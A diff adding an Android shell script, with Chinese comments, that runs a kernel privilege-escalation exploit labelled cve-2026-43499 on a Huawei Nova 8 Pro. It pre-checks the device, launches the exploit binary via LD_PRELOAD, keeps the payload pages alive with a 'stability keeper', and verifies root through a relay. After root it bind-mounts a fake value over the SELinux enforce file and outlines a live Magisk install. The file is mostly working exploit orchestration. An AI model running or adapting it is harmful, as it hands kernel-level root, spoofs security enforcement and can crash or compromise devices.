@@ -1,0 +1,593 @@
+#!/system/bin/sh
+# =====================================================================
+# BRQ-AN00 (Nova 8 Pro / 麒麟 985 / HarmonyOS 4.2.0.121 / 5.10.43)
+# V5b3 · 唯一入口脚本（手机本地执行，不需要电脑、不需要 adb）
+#
+# ★ 本文件取代以下旧文件，请只保留这一份，避免拿错版本：
+#     brq_run_v4.txt / brq_run_v5.txt / brq_prep_v5.txt
+#     brq_rescue_log.txt / brq_run_v5b2.txt / brq_post_root.txt
+#     brq_v5b3.txt  ← V5b3 相对它【只改一处】：启用 stability keeper
+#
+# ---------------------------------------------------------------------
+# V5b3 唯一改动依据（run9 真机实证 + 源码逐行核对）
+#
+# run9 全链成功：rc=0 / relay=1 / hu deploy ok=1 / uid=0(root) / hu_rc=0 /
+#   hvc3 state.policy -> fake（不是 fake+8）/ avc PRE-flush 在 [S4] 前 /
+#   53 页 sidtab 全 read=4096 / 日志完整落盘无 NUL（sync 修复生效）。
+# 但 ~20 秒后系统【自动重启】→ live root 全丢。
+#
+# 根因是保活，不是提权：
+#   • run9 日志: "keeper: skipped (NO_KEEPER, V5)" +
+#     "stability keeper pid=-1 retaining reclaimed kernel pages"
+#   • LIO selinux_spoof.c:45 "payload 页 fallback（exp64 hold +
+#     stability keeper 保持）"；LIO README §8.2 "不要中途杀进程：relay
+#     依赖 exp64 子进程保持 payload 页；进程没了 root 通道即失效"
+#   • selinux_spoof.h: "init kill adbd's whole process cgroup →
+#     pstore 267s put_cred_rcu slub BUG / 73s symtab_search UAF
+#     after the keeper died"
+#   • api.c:177 parked exp64 child 没有 setsid；主进程/终端会话一结束
+#     它收 SIGHUP 被杀 → 持有 pipe fds 全关 → payload 页回 buddy →
+#     state.policy 指向 freed 页 → 下一次 AVC 决策 panic → 自动重启
+#   • keeper 的实现（main.c:136）有 PR_SET_PDEATHSIG=0 + setsid() +
+#     关 stdio + nanosleep 86400s，且 fork 继承完整 fd 表 → 即使
+#     App 会话与 parked child 都没了，fd 仍开着、页不回 buddy
+#   • keeper 在 exploit_ok 之后 fork（main.c:261），此时 fake policy
+#     已 live 且语义已修好（run9 证实 fk=fake），fork 的 AVC 检查能过；
+#     V5 旧注释里"keeper fork 会崩"的前提（fake+8）已不成立
+#
+# → 去掉 NO_KEEPER=1，不改任何二进制、不动 target.h、不动 exploit 逻辑。
+#
+# ---------------------------------------------------------------------
+# postroot 修订（依据 post_root.log 真机报错）
+#
+#   BRQ 内嵌的 hu 是 V3 原件（WLZ 基线），main() 只认 -c / -t / -h；
+#   LIO 版 hu.c 2026-11-29 才新增 `-f <script>` 分支。二进制里确实没有
+#   "hu -f" 字符串。所以 old postroot 的 `hu -f "$SE"` 落到"拼接所有
+#   argv"分支 → cmd="-f /data/local/tmp/se_off.sh" → relay 交给 sh 时
+#   -f 被当选项 → `sh: sh: - : unknown option`，脚本一行都没跑。
+#   改为【拼接形式】`hu sh <脚本>`（零引号依赖，BRQ hu 一直支持）。
+#   Magisk 段里"或 hu -f <脚本>"同样作废，一并改掉。
+# ---------------------------------------------------------------------
+#   LIO ENV.md 默认 NO_KEEPER=1 是【PC adb 场景】：adbd 进程组一直活着；
+#   手机本地「运行命令」App 的会话生命周期不同，不能照抄。
+# ---------------------------------------------------------------------
+#
+# 用法（全部放 /sdcard/Download/ 下，用 sh 执行）：
+#   sh brq_v5b3.txt              = rescue（默认，纯只读，强制重启后先跑这个）
+#   sh brq_v5b3.txt rescue      = 同上
+#   sh brq_v5b3.txt check       = 下轮预检（不跑 exploit）
+#   sh brq_v5b3.txt go          = 预检通过才跑 exploit（内部自动调 check）
+#   sh brq_v5b3.txt postroot    = 只有拿到 uid=0 之后才跑（SELinux 显示层）
+#
+# ---------------------------------------------------------------------
+# 设计依据 / 三处纠正（仔细核过源码，不照搬网上泛化建议）
+#
+# 1) run8.log 4714 字节全 0x00 的根因：V5 系列把 V4 的 sync 弄丢了。
+#    V4 脚本在 105/128/134 行各有一次 `sync`；V5 的 log() 只剩
+#    `echo >> "$L"`，且 cp 到 /sdcard 放在【跑完之后】。
+#    黑屏软锁死 → 长按电源强制重启 ≈ 掉电 → page cache 脏页丢失，
+#    但 inode 的 size 已在 write() 时更新到 4714（对照 run7 完整日志
+#    5356 字节，量级一致），所以重启后读出一片 0x00。
+#    ★ 真正修复是【补回 sync】，不是"镜像到 sdcard"。
+#      /sdcard 走 FUSE，sync 对它的保证反而弱于 /data/local/tmp；
+#      镜像只是额外保险，主保是 /data/local/tmp 的原件。
+#
+# 2) C 侧落盘机制（核实过 utils.h / preload.c / fops.c）：
+#      EXP_LOG=1 → fopen("/data/local/tmp/exp.log","a")，每条 pr_* 有
+#                  fflush(g_logfile)（只到 page cache，不是 fsync）
+#      stdout    → set_unbuffer()，重定向到 $L，关键节点共 23 处 fsync(1)
+#    因此 $L 在关键步骤之后是抗掉电的，但【不能承诺尾部日志必存】：
+#    若崩在第一个 fsync 之前，或黑屏后内核回写线程也被卡住，仍会丢。
+#    → 脚本只在 exploit【之外】做 sync；不在运行期起守护，
+#      因为全局 sync 会撞 stamp/trigger 的极窄竞态窗口（V4 已验证）。
+#
+# 3) 旧预检硬卡 uptime>=600s 与两篇资料的判据冲突：
+#      指南 §9.4「先在设备刚启动时尝试（内存状态最新鲜）」
+#      LIO ENV.md REPRO_COOLDOWN 默认 0，「设备发热时才用 600~900」
+#      LIO 踩坑 §8.3 的冷却是【连续多轮同 boot 调试之间】降温 50→34°C
+#    我们每次失败都是长按电源强制重启 = 已断电冷却 + 内存重置，
+#    再等 600 秒反而错过窗口。本版改为：
+#      硬门槛只留 60 秒（等 sys.boot_completed / 桌面稳定，避免服务未起）；
+#      冷却改为软提示（仅"未断电冷却过且已连败"时才建议再静置）。
+#
+# 其它防错：
+#   - 所有 env 名都对 V5b 源码逐个核对过 getenv/env_int，确实生效
+#   - 不再用 `env` 命令（改 sh 前置赋值，少一个 toybox 依赖）
+#   - printf 代替 echo（不解释 -n / 反斜杠）
+#   - sha256sum 三级 fallback；不再写死旧的 size=2487776（那是 fix2 的）
+#   - 去 ANSI 色码用 tr -d '\033' + sed 's/\[[0-9;]*m//g'，
+#     不依赖 toybox sed 是否支持 \x1b 转义
+#   - 全 0 判定双保险（tr -d '\000' 计数 + grep -a 找可打印字符）
+#   - 默认值是只读的 rescue，误敲也不会触发 exploit
+# =====================================================================
+
+D=/sdcard/Download
+V5DIR=$D/V5
+BIN=$V5DIR/cve-2026-43499
+LOGDIR=$D/brq_logs
+RESCUE=$LOGDIR/rescued
+POISON=/data/local/tmp/.cve_miscfops_poison
+HU=/dev/.hagisk_dev/hu
+SHA_V5B=4f637f884625c563676e77fd7d71d4e97e25a86f979f675f3cd5cba5c8ea6f8f
+
+ACTION=${1:-rescue}
+case "$ACTION" in
+  rescue|check|go|postroot) ;;
+  -h|--help|help)
+    printf '%s\n' "用法: sh brq_v5b3.txt [rescue|check|go|postroot]（默认 rescue，只读）"
+    exit 0 ;;
+  *)
+    printf '%s\n' "[FAIL] 未知参数 '$ACTION'；可用: rescue / check / go / postroot"
+    exit 1 ;;
+esac
+
+REPORT=
+
+# ---- 通用小工具 -----------------------------------------------------
+p() {   # 打印到屏幕；若 REPORT 非空，同时追加到报告
+  printf '%s\n' "$*"
+  [ -n "$REPORT" ] && printf '%s\n' "$*" >> "$REPORT"
+  :
+}
+log() { # 只追加主日志，不刷屏（exploit 期间用）
+  printf '%s\n' "$*" >> "$L"
+}
+do_sync() {
+  sync 2>/dev/null || toybox sync 2>/dev/null || busybox sync 2>/dev/null || :
+}
+sha_of() {
+  _f=$1; _s=
+  _s=$(sha256sum "$_f" 2>/dev/null | cut -d' ' -f1)
+  [ -n "$_s" ] || _s=$(toybox sha256sum "$_f" 2>/dev/null | cut -d' ' -f1)
+  [ -n "$_s" ] || _s=$(busybox sha256sum "$_f" 2>/dev/null | cut -d' ' -f1)
+  [ -n "$_s" ] || return 1
+  printf '%s' "$_s"
+}
+strip_esc() {   # 去 ESC，再去 [32m 之类的色码；POSIX BRE，toybox sed 可用
+  tr -d '\033' | sed 's/\[[0-9;]*m//g'
+}
+has_content() { # 0=有内容，1=全 NUL / 空 / 不存在
+  _f=$1
+  [ -f "$_f" ] || return 1
+  _n=$(tr -d '\000' < "$_f" 2>/dev/null | wc -c)
+  _n=$(printf '%s' "$_n" | tr -d ' \011\012\015')
+  case "$_n" in
+    ''|*[!0-9]*) ;;
+    *) [ "$_n" -gt 0 ] && return 0 ;;
+  esac
+  grep -aq '[[:print:]]' "$_f" 2>/dev/null && return 0
+  return 1
+}
+find_free_n() {
+  # 取现有最大编号 +1，而不是"找第一个空洞"。
+  # 后者在历史日志被清过时会重用 run0/run1，让人分不清是新一跑还是旧日志。
+  _max=-1
+  for _f in /data/local/tmp/run*.log "$LOGDIR"/run*.log; do
+    [ -f "$_f" ] || continue
+    _b=$(basename "$_f")
+    _num=${_b#run}; _num=${_num%.log}
+    case "$_num" in
+      ''|*[!0-9]*) continue ;;
+      *) [ "$_num" -gt "$_max" ] && _max=$_num ;;
+    esac
+  done
+  printf '%s' $((_max + 1))
+}
+cmdline_first() {
+  tr '\0' '\n' < "$1/cmdline" 2>/dev/null | head -1
+}
+
+# =====================================================================
+# rescue —— 强制重启后先跑，纯只读，绝对不触发 exploit
+# =====================================================================
+do_rescue() {
+  mkdir -p "$RESCUE" || { printf '%s\n' "[FAIL] 无法创建 $RESCUE"; exit 1; }
+  REPORT=$RESCUE/rescue_report.txt
+  : > "$REPORT" || { printf '%s\n' "[FAIL] 报告不可写"; exit 1; }
+
+  p "==== BRQ-AN00 日志抢救 / 取证  $(date) ===="
+  p "只读：不跑 exploit、不删文件、不 kill 进程"
+  p ""
+
+  p "---- 1) 当前 boot ----"
+  CUR=$(cat /proc/sys/kernel/random/boot_id 2>/dev/null)
+  OLD=$(cat "$POISON" 2>/dev/null)
+  UP=$(cut -d' ' -f1 /proc/uptime 2>/dev/null); UP=${UP%%.*}
+  p "  uptime  : ${UP:-?}s"
+  p "  boot_id : ${CUR:-?}"
+  p "  poison  : ${OLD:-(none)}"
+  if [ -n "$OLD" ] && [ -n "$CUR" ] && [ "$CUR" = "$OLD" ]; then
+    p "  [FAIL] poison 仍属于本次 boot —— 说明没真重启 / misc_fops 未恢复"
+    p "         必须长按电源 10~15 秒强制重启，别原地重跑"
+  else
+    p "  [OK] poison 已随重启失效（按 boot_id 比对，无需手动删除）"
+  fi
+  p ""
+
+  p "---- 2) 核对二进制版本（防止拿错包）----"
+  for _b in "$BIN" "$D/V4A2/cve-2026-43499" /data/local/tmp/cve.so; do
+    [ -f "$_b" ] || continue
+    _sz=$(wc -c < "$_b" | tr -d ' \011\012')
+    _sha=$(sha_of "$_b" 2>/dev/null)
+    p "  $_b"
+    p "    size=$_sz  sha=${_sha:-(本机无 sha256sum)}"
+    case "${_sha:-}" in
+      "$SHA_V5B") p "    => V5b（当前推荐版）" ;;
+      0677285e*)  p "    => 旧 V5，缺 sidtab 16MB 截断，请换 V5b" ;;
+      3ded1336*)  p "    => V4-A fix2，更早版本，请换 V5b" ;;
+      "")         p "    => 无法判定，请肉眼比对 sha" ;;
+      *)          p "    => 未知版本，别跑，先发我确认" ;;
+    esac
+  done
+  p ""
+
+  # ---- 3) 本次自动重启的 pstore / ramoops -----------------------------
+  # 手动强制重启（run0~run8）通常写不进 ramoops；run9 是内核 panic 后
+  # 【自动重启】，/sys/fs/pstore 第一次可能有 console-ramoops /
+  # dmesg-ramoops。旧版 rescue 只扫历史归档，会漏掉这份最值钱的现场。
+  p "---- 3) 主动抓【本次自动重启】的 pstore / ramoops ----"
+  PS=$RESCUE/pstore_auto.txt
+  : > "$PS"
+  _pn=0
+  for _f in /sys/fs/pstore/* /proc/last_kmsg; do
+    [ -r "$_f" ] || continue
+    printf '== %s\n' "$_f" >> "$PS"
+    head -c 262144 "$_f" >> "$PS" 2>/dev/null
+    printf '\n' >> "$PS"
+    _pn=$((_pn + 1))
+  done
+  if [ "$_pn" -gt 0 ] && has_content "$PS"; then
+    p "  [OK] 抓到 $_pn 个节点 → $PS（务必发我，这是内核自己的死亡现场）"
+    p "  ---- 关键行 ----"
+    grep -aiE 'panic|oops|BUG:|security_compute|put_cred|symtab|slub|Unable|Call trace|PC is at|LR is at|avc' "$PS" 2>/dev/null \
+      | head -25 | while IFS= read -r _l || [ -n "$_l" ]; do p "    $_l"; done
+  else
+    p "  [空] pstore 不可读或无内容（shell 域被 SELinux 拦属正常，不是脚本失败）"
+  fi
+  p ""
+
+  p "---- 4) 扫描日志原件，判全 0 ----"
+  p "  （/data/local/tmp 重启不清空，原件优先级高于 /sdcard 镜像）"
+  _found=0
+  for _f in /data/local/tmp/run*.log /data/local/tmp/exp*.log \
+            /data/local/tmp/pstore_run*.txt /data/local/tmp/.khrootd.log \
+            "$LOGDIR"/run*.log "$LOGDIR"/exp*.log; do
+    [ -f "$_f" ] || continue
+    _sz=$(wc -c < "$_f" | tr -d ' \011\012')
+    if has_content "$_f"; then
+      _base=$(basename "$_f")
+      _dst=$RESCUE/$_base
+      # 同名冲突（tmp 与 sdcard 各一份，或重复跑 rescue）时递增后缀，永不覆盖
+      _i=1
+      while [ -e "$_dst" ]; do
+        _i=$((_i + 1)); _dst=$RESCUE/$_base.$_i
+      done
+      if cp "$_f" "$_dst" 2>/dev/null; then
+        p "  [OK]   $_f  size=$_sz  → 已存 $_dst"
+        _found=$((_found + 1))
+      else
+        p "  [WARN] $_f  size=$_sz  有内容但拷贝失败，请直接从原路径取"
+      fi
+    elif [ "${_sz:-0}" = "0" ]; then
+      p "  [空]   $_f  size=0  空文件（pstore 无内容属正常，不是丢数据）"
+    else
+      p "  [空]   $_f  size=$_sz  全 0x00，数据未落盘，这份没法用"
+    fi
+  done
+  p "  可用文件数: $_found"
+  p ""
+
+  p "---- 5) 最近一份可用【主日志】的内容 ----"
+  # 必须优先 run*.log：exp.log 只是 C 侧 fflush 的补充，且 mtime 往往更晚，
+  # 直接 ls -t 全选会挑到它，让用户误以为那就是本轮全貌。
+  _latest=$(ls -t "$RESCUE"/run*.log 2>/dev/null | head -1)
+  [ -z "$_latest" ] && _latest=$(ls -t "$RESCUE"/exp*.log 2>/dev/null | head -1)
+  if [ -n "$_latest" ]; then
+    p "  文件: $_latest"
+    p "  注意：若本轮日志全 0，这里显示的可能是上一轮的旧日志，别当成本轮"
+    p "  ---------- 前 22 行 ----------"
+    head -22 "$_latest" | strip_esc
+    head -22 "$_latest" | strip_esc >> "$REPORT"
+    p "  ---------- 后 35 行 ----------"
+    tail -35 "$_latest" | strip_esc
+    tail -35 "$_latest" | strip_esc >> "$REPORT"
+  else
+    p "  [!] 一份可用日志都没捞到 —— 本轮确实没落盘"
+    p "      下一跑用本文件 go（已补回 sync），并尽量在黑屏前多等几十秒"
+    p "      再长按电源，给内核回写线程留时间"
+  fi
+  p ""
+
+  p "---- 6) 残留进程（只列，不 kill）----"
+  _me=$$; _pp=$PPID; _cnt=0
+  for _d in /proc/[0-9]*; do
+    [ -r "$_d/cmdline" ] || continue
+    _pid=${_d##*/}
+    [ "$_pid" = "$_me" ] && continue
+    [ "$_pid" = "$_pp" ] && continue
+    _c=$(cmdline_first "$_d")
+    case "${_c:-}" in
+      /data/local/tmp/cve-exp64*|/data/local/tmp/cve.so*|*cve43499-hold*)
+        p "  $_pid : $_c"; _cnt=$((_cnt + 1)) ;;
+    esac
+  done
+  [ "$_cnt" = 0 ] && p "  无残留" || p "  共 $_cnt 个（check/go 会自动清）"
+  p ""
+
+  p "---- 7) 下一步 ----"
+  p "  • 把 $RESCUE/ 里的 .log 与本报告发我，才能定位卡在哪一步"
+  p "  • 静置、清后台、飞行模式、插电、别开 Hagisk、亮度调低别熄屏"
+  p "  • 确认无误后:  sh $D/brq_v5b3.txt check"
+  p "               sh $D/brq_v5b3.txt go"
+  p "  • 别删 poison 标记、别同 boot 重跑、别刷分区（BL 锁 + AVB green）"
+  p ""
+  p "报告: $REPORT"
+}
+
+# =====================================================================
+# check —— 下轮预检（go 内部也会调用）
+# =====================================================================
+do_check() {
+  _ok=1
+
+  # 1) poison 必须已随重启失效
+  _cur=$(cat /proc/sys/kernel/random/boot_id 2>/dev/null)
+  _old=$(cat "$POISON" 2>/dev/null)
+  if [ -n "$_old" ] && [ -n "$_cur" ] && [ "$_cur" = "$_old" ]; then
+    p "[FAIL] poison 仍是本次 boot（misc_fops 未恢复）→ 长按电源强制重启"
+    _ok=0
+  elif [ -z "$_old" ]; then
+    p "[OK] 无 poison 标记"
+  else
+    p "[OK] poison 属于上一次 boot，已失效  cur=$_cur"
+  fi
+
+  # 2) 桌面是否就绪（读不到就跳过，不误伤）
+  _bc=$(getprop sys.boot_completed 2>/dev/null)
+  if [ -z "$_bc" ]; then
+    p "[WARN] 读不到 sys.boot_completed，跳过该项（非致命）"
+  elif [ "$_bc" != "1" ]; then
+    p "[FAIL] 桌面尚未就绪 (sys.boot_completed=$_bc)，等进桌面再跑"
+    _ok=0
+  else
+    p "[OK] 桌面已就绪"
+  fi
+
+  # 3) 硬门槛只留 60s；冷却改软提示（依据见文件头第 3 条）
+  _up=$(cut -d' ' -f1 /proc/uptime 2>/dev/null); _up=${_up%%.*}
+  case "${_up:-}" in
+    ''|*[!0-9]*) p "[WARN] uptime 读不到，跳过该项" ;;
+    *)
+      if [ "$_up" -lt 60 ]; then
+        p "[FAIL] uptime=${_up}s < 60s：刚重启，服务还在起，等 1 分钟"
+        _ok=0
+      else
+        p "[OK] uptime=${_up}s（不再硬卡 600s：刚启动内存状态最新鲜）"
+      fi
+      ;;
+  esac
+  p "  提示：仅当【本轮之前没断电冷却过、且已连续失败】才需再静置 10~15 分钟"
+  p "        （LIO 踩坑 §8.3 / 指南 §9.4；强制重启本身已完成断电冷却）"
+
+  # 4) 清残留（精确匹配，跳过自身与父进程）
+  _me=$$; _pp=$PPID; _killed=0
+  for _d in /proc/[0-9]*; do
+    [ -r "$_d/cmdline" ] || continue
+    _pid=${_d##*/}
+    [ "$_pid" = "$_me" ] && continue
+    [ "$_pid" = "$_pp" ] && continue
+    _c=$(cmdline_first "$_d")
+    case "${_c:-}" in
+      /data/local/tmp/cve-exp64*|/data/local/tmp/cve.so*|*cve43499-hold*)
+        if kill -9 "$_pid" 2>/dev/null; then
+          _killed=$((_killed + 1))
+        fi ;;
+    esac
+  done
+  p "[OK] 残留清理完成，killed=$_killed"
+
+  # 5) 二进制与 sha（不再写死 size）
+  if [ ! -f "$BIN" ]; then
+    p "[FAIL] 找不到 $BIN（BRQ-AN00-V5b.zip 没解压？）"; _ok=0
+  else
+    _sha=$(sha_of "$BIN" 2>/dev/null)
+    if [ -z "$_sha" ]; then
+      p "[WARN] 本机三种 sha256sum 都不可用，跳过哈希核对"
+      p "       请自行确认 size=2488976（V5b）；2488632=旧V5，2487776=fix2"
+    elif [ "$_sha" != "$SHA_V5B" ]; then
+      p "[FAIL] sha=$_sha 不是 V5b，重新解压 BRQ-AN00-V5b.zip"; _ok=0
+    else
+      p "[OK] binary size=$(wc -c < "$BIN" | tr -d ' \011\012')  sha=V5b"
+    fi
+  fi
+
+  p "---- 跑之前手动确认 ----"
+  p "  1. 亮度调低、别动屏幕、别开其它 App（不要熄屏：本地终端会被冻结）"
+  p "  2. 清后台、飞行模式、插电、别开 Hagisk"
+  p "  3. 本 boot 只跑这一次；CFI miss / 黑屏就强制重启，别原地重跑"
+  p "  4. EXPLOIT_ATTEMPTS 在 go 里写死为 1，不要改"
+
+  return $((1 - _ok))
+}
+
+# =====================================================================
+# go —— 预检通过才跑 exploit
+# =====================================================================
+do_go() {
+  mkdir -p "$LOGDIR" || { printf '%s\n' "[FAIL] 无法创建 $LOGDIR"; exit 1; }
+  REPORT=$LOGDIR/check_last.txt
+  : > "$REPORT"
+  p "==== BRQ-AN00 V5b3 预检  $(date) ===="
+  if ! do_check; then
+    p "== 预检未通过，不启动 exploit =="
+    exit 1
+  fi
+  REPORT=   # 之后改用 log()，不再刷屏
+
+  N=$(find_free_n)
+  L=/data/local/tmp/run$N.log
+  MIRROR=$LOGDIR/run$N.log
+  : > "$L" || { printf '%s\n' "[FAIL] 主日志不可写 $L"; exit 1; }
+
+  log "==================== RUN $N (V5b3 / keeper-enabled / sync-guarded) ===================="
+  log "$(date)"
+  log "$(uname -a)"
+  log "fingerprint: $(getprop ro.build.fingerprint 2>/dev/null)"
+  log "-- binary --"
+  ls -l "$BIN" >> "$L" 2>&1
+  # 全部走 log()，由 printf '%s\n' 保证换行：
+  # sha_of / boot_id / poison 的原文都不一定带尾换行，直接 >> 会与下一行粘连。
+  log "sha256: $(sha_of "$BIN" 2>/dev/null || printf '(sha256sum unavailable)')"
+  log "-- uptime / boot / poison --"
+  log "uptime : $(cut -d' ' -f1 /proc/uptime 2>/dev/null)"
+  log "boot_id: $(cat /proc/sys/kernel/random/boot_id 2>/dev/null)"
+  log "poison : $(cat "$POISON" 2>/dev/null || printf '(none)')"
+  log "-- 后台守护: 无（运行期不做 sync，避免撞 stamp/trigger 极窗）--"
+  log "[V5b3] NO_KEEPER removed: stability keeper WILL fork (holds payload page fds)"
+
+  # 上次崩溃现场，只读归档；pstore 在 shell 域常被拒，读不到属正常
+  P=/data/local/tmp/pstore_run$N.txt
+  : > "$P"
+  for _f in /sys/fs/pstore/* /proc/last_kmsg; do
+    [ -r "$_f" ] || continue
+    printf '== %s\n' "$_f" >> "$P"
+    head -c 65536 "$_f" >> "$P" 2>/dev/null
+    printf '\n' >> "$P"
+  done
+  if [ -s "$P" ]; then log "  pstore: 已归档 $P"; else log "  pstore: 不可读或无内容（属正常）"; fi
+
+  # 每次重投 cve.so：preload 成功会自行 unlink
+  cp "$BIN" /data/local/tmp/cve.so || { log "[FAIL] cp cve.so 失败"; printf '%s\n' "[FAIL] cp cve.so 失败"; exit 1; }
+  chmod 644 /data/local/tmp/cve.so
+  rm -f /data/local/tmp/exp.log
+
+  # ★ 关键修复：exploit 启动【之前】把头部落盘。
+  #   shell 的 >> 与 C 侧 stdout 都以 O_APPEND 写同一文件，不会互相覆盖。
+  #   这之后的日志由 C 侧 23 处 fsync(1) 分段保证，脚本不再介入。
+  log "[V5b2] head complete; syncing BEFORE exploit"
+  log "==================== EXPLOIT START ===================="
+  log "$(date)"
+  do_sync
+  cp "$L" "$MIRROR" 2>/dev/null
+  do_sync
+
+  # env 名逐个对 V5b 源码核过 getenv/env_int；用 sh 前置赋值，不用 env 命令
+  LD_PRELOAD=/data/local/tmp/cve.so \
+  EXP_LOG=1 ROOTSVC=1 SVC_PERM=1 \
+  SVC_FINAL_INIT=1 SVC_CTX_NAME=off \
+  SKIP_CGROUP=1 \
+  EXPLOIT_ATTEMPTS=1 \
+  /system/bin/true >> "$L" 2>&1
+  RC=$?
+
+  log "==================== EXPLOIT END rc=$RC ===================="
+  do_sync
+  cp "$L" "$MIRROR" 2>/dev/null
+  do_sync
+
+  log "-- /dev/.hagisk_dev/hu -c id --"
+  "$HU" -c id >> "$L" 2>&1
+  HRC=$?
+  log "hu_rc=$HRC"
+  log "$(date)"
+
+  do_sync
+  cp "$L" "$MIRROR" 2>/dev/null
+  do_sync
+  if [ -f /data/local/tmp/exp.log ]; then
+    cp /data/local/tmp/exp.log "$LOGDIR/exp_run$N.log" 2>/dev/null
+  fi
+
+  printf '%s\n' "RUN $N  rc=$RC  hu_rc=$HRC"
+  tail -n 6 "$L" | strip_esc
+  printf '%s\n' "日志: $L"
+  printf '%s\n' "镜像: $MIRROR"
+  printf '%s\n' "若这次没自动重启: 别杀 cve43499-hold 进程，别退终端 App"
+  printf '%s\n' "若仍自动重启: 先跑 rescue 捞 pstore，再发我日志"
+  printf '%s\n' "黑屏请长按电源强制重启，然后: sh $D/brq_v5b3.txt rescue"
+}
+
+# =====================================================================
+# postroot —— 只有 uid=0 / hu_rc=0 之后才跑
+# =====================================================================
+do_postroot() {
+  mkdir -p "$LOGDIR" || exit 1
+  REPORT=$LOGDIR/post_root.log
+  : > "$REPORT"
+  p "==== 提权成功后：SELinux 显示层  $(date) ===="
+
+  [ -x "$HU" ] || { p "[FAIL] 找不到 $HU —— 提权没成功，先跑 go"; exit 1; }
+  _id=$("$HU" -c id 2>/dev/null)
+  case "$_id" in
+    uid=0*) p "[OK] relay 可用: $_id" ;;
+    *) p "[FAIL] hu 没拿到 uid=0（得到: ${_id:-空}），别往下走"; exit 1 ;;
+  esac
+
+  # 行为层 hvc3 已生效；显示层需 bind mount（指南 §2.3.6 / §9.3.7）
+  # 华为把 get_selinux_enforcing 编译成 mov w0,#1; ret，没有可写内核变量
+  SE=/data/local/tmp/se_off.sh
+  cat > "$SE" <<'EOF'
+#!/system/bin/sh
+F=/data/local/tmp/.se_permissive
+printf '0\n' > "$F"
+chmod 644 "$F"
+umount -l /sys/fs/selinux/enforce 2>/dev/null
+mount -o bind "$F" /sys/fs/selinux/enforce 2>&1
+echo "relay-ns enforce   = $(cat /sys/fs/selinux/enforce 2>/dev/null)"
+echo "relay-ns getenforce = $(getenforce 2>/dev/null)"
+EOF
+  chmod 755 "$SE"
+  p "---- 在 relay 所在 mount namespace 执行 bind mount ----"
+  # BRQ 内嵌 hu 无 -f 分支；用拼接形式 `hu sh <脚本>`（argc>1 分支会把
+  # argv[1..] 拼成 "sh /data/local/tmp/se_off.sh" 交给 relay）。
+  # `|| [ -n "$_l" ]` 保住没有尾换行的最后一行（POSIX while-read 经典坑）
+  # 注意：管道右侧是子 shell，变量赋值回不来；是否跑成功靠下面 grep REPORT 判定
+  "$HU" sh "$SE" 2>&1 | while IFS= read -r _l || [ -n "$_l" ]; do p "  $_l"; done
+
+  p "---- 自校验：普通 shell 是否也看得到（全局可见判据）----"
+  _e=$(getenforce 2>/dev/null)
+  _f=$(cat /sys/fs/selinux/enforce 2>/dev/null)
+  p "  普通 shell getenforce = ${_e:-?}"
+  p "  普通 shell enforce    = ${_f:-?}"
+  if [ "$_e" = "Permissive" ] || [ "$_f" = "0" ]; then
+    p "[OK] 显示层全局生效，Hagisk / Magisk 管理器不会再因 getenforce 拒绝执行"
+  else
+    # 从 hu 输出里判断是否真的跑到了脚本末尾（上一步的 relay-ns 行）
+    if grep -q 'relay-ns' "$REPORT" 2>/dev/null; then
+      p "[WARN] bind mount 已执行，但普通 shell 仍 Enforcing —— 只落在 relay 私有 ns"
+      p "       手机本地 App 域与 relay 的 mnt ns 可能不同（LIO 是 adb 场景）"
+    else
+      p "[WARN] bind mount 未执行成功（hu 输出里没有 relay-ns 行），检查上面报错"
+    fi
+    p "       不影响 root / hu / hvc3 行为层 permissive；仅可能让管理器自己拒跑"
+  fi
+
+  p "---- Magisk live（可选，别急着做）----"
+  p "  1) 解压 BRQ-Magisk-live.zip 到 /data/local/tmp/magisk-adb/"
+  p "     （必须含 assets/，device.sh:196 会 cp assets/*.sh）"
+  p "  2) 用【拼接形式】，hu -c 只取 argv[2]、多词会被拆坏："
+  p "     $HU sh /data/local/tmp/magisk-adb/magisk-43499-device.sh up"
+  p "     多行脚本先写成文件，再用: $HU sh <脚本>（BRQ 内嵌 hu 无 -f）"
+  p "  3) 三条红线："
+  p "     - 别跑 magiskpolicy --live（与假 policydb 冲突 → init SIGSEGV）"
+  p "     - zygisk 必须在 magiskd 首启【之前】写 sqlite（device.sh 已做）"
+  p "     - 别用 magisk --stop（会卸掉 /debug_ramdisk tmpfs）"
+  p "  4) 软重启保 Magisk；硬重启全丢，要重跑 go"
+  p "---- 可逆 ----"
+  p "  $HU umount /sys/fs/selinux/enforce"
+  p "报告: $REPORT"
+}
+
+# =====================================================================
+case "$ACTION" in
+  rescue)   do_rescue ;;
+  check)    mkdir -p "$LOGDIR"; REPORT=$LOGDIR/check_last.txt; : > "$REPORT"
+            p "==== BRQ-AN00 V5b3 预检  $(date) ===="
+            if do_check; then
+              p "==== 预检通过；确认后贴: sh $D/brq_v5b3.txt go ===="
+            else
+              p "==== 预检未通过，不要跑 exploit ===="; exit 1
+            fi ;;
+  go)       do_go ;;
+  postroot) do_postroot ;;
+esac
